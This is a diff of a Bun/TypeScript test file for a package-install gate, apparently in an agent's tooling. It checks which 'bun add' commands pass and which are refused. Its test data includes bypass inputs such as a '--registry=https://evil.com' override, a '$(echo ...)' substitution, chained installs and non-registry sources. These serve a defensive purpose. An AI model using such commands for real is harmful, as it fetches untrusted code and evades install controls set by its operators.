@@ -162,12 +162,51 @@ test("a bare bun install takes a hand-added package only while the run installs 
   );
 });
 
-test("every install refuses a package from outside the registry, and the shell installs only bare", async () => {
-  const { commands, shellRefusal } = gate("allow");
-  expect(await shellRefusal("bun add date-fns")).toBe(
+test("installsFreely allows unplanned packages via install_planned_packages and safe shell registry adds", async () => {
+  const free = gate("allow");
+  const planned = await free.install(["left-pad", "xlsx@0.17.0"]);
+  expect(planned.isError).toBeUndefined();
+  expect(free.commands).toEqual([
+    "bun add --exact --cwd 'server' 'left-pad' 'xlsx@0.17.0'",
+  ]);
+
+  expect(await free.shellRefusal("bun add date-fns")).toBeUndefined();
+  expect(
+    await free.shellRefusal("bun add --cwd server -D @slack/web-api@7.0.0 zod"),
+  ).toBeUndefined();
+  expect(await free.shellRefusal("cd server && bun add zod")).toBeUndefined();
+
+  // Ask and deny still block shell registry adds.
+  expect(await gate("ask").shellRefusal("bun add date-fns")).toBe(
     "package_install_refused",
   );
-  expect(await shellRefusal("npx some-tool")).toBe("package_install_refused");
+  expect(await gate("deny").shellRefusal("bun add date-fns")).toBe(
+    "package_install_refused",
+  );
+});
+
+test("every install refuses non-registry sources, remote runners, and shell bypasses even when installsFreely is on", async () => {
+  const { commands, shellRefusal } = gate("allow");
+  for (const unsafeSource of [
+    "bun add github:someone/thing",
+    "bun add https://example.com/thing.tgz",
+    "bun add file:../thing",
+    "bun add ../thing",
+    "bun add someone/thing",
+    "bun add zod && bun add github:a/b",
+    "bun add zod || bun add file:../x",
+  ]) {
+    expect(await shellRefusal(unsafeSource)).toBe("package_source_refused");
+  }
+  for (const refusedCommand of [
+    "npx some-tool",
+    "bunx some-tool",
+    "bun add --registry=https://evil.com zod",
+    "bun add --cwd ../outside zod",
+    "bun add $(echo github:a/b)",
+  ]) {
+    expect(await shellRefusal(refusedCommand)).toBe("package_install_refused");
+  }
   expect(commands).toEqual([]);
   for (const packageJson of [
     { dependencies: { thing: "github:someone/thing" } },
@@ -180,6 +219,9 @@ test("every install refuses a package from outside the registry, and the shell i
   ]) {
     const outside = gate("allow", packageJson);
     expect(await outside.shellRefusal("bun install")).toBe(
+      "package_source_refused",
+    );
+    expect(await outside.shellRefusal("bun add zod")).toBe(
       "package_source_refused",
     );
     expect((await outside.install(["zod"], PACKAGE_INSTALL_TOOL)).isError).toBe(
